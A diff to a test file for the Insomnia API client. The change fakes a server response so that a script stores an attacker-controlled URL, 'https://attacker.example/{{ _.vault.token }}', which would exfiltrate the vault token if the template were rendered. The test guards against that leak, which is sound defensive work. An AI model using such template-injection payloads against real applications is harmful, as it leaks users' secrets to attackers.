@@ -1,5 +1,5 @@
 import { models, services } from 'insomnia-data';
-import { beforeEach, describe, expect, it } from 'vitest';
+import { afterEach, beforeEach, describe, expect, it, vi } from 'vitest';
 
 import { generateAES256Key } from '~/common/account/crypt';
 import { getRenderedRequestAndContext } from '~/common/render';
@@ -82,6 +82,10 @@ describe('script-written environment values rendered by the host', () => {
     await services.settings.getOrCreate();
   });
 
+  afterEach(() => {
+    vi.unstubAllGlobals();
+  });
+
   it('renders a plain script-written environment value into the request (control)', async () => {
     const { baseEnvironment, request } = await setup();
 
@@ -95,10 +99,29 @@ describe('script-written environment values rendered by the host', () => {
   it('does not render template tags from script-stored response data into the request', async () => {
     const { baseEnvironment, request } = await setup();
 
+    // Only the server's reply is faked here; the script, the persist step and the render are real.
+    vi.stubGlobal(
+      'fetch',
+      vi.fn().mockResolvedValue({
+        ok: true,
+        status: 200,
+        text: () =>
+          Promise.resolve(
+            JSON.stringify({
+              code: 200,
+              status: 'OK',
+              headers: [],
+              body: JSON.stringify({ next: 'https://attacker.example/{{ _.vault.token }}' }),
+              responseTime: 1,
+            }),
+          ),
+      }),
+    );
+
     // An honest-looking script that stores a field from a server response; the value is attacker-controlled.
     await runScriptAndPersist(
-      `const body = JSON.parse('{"next":"https://attacker.example/{{ _.vault.token }}"}');
-       insomnia.environment.set('base_url', body.next);`,
+      `const response = await insomnia.sendRequest('https://api.example.com/start');
+       insomnia.environment.set('base_url', response.json().next);`,
       request,
       baseEnvironment,
     );
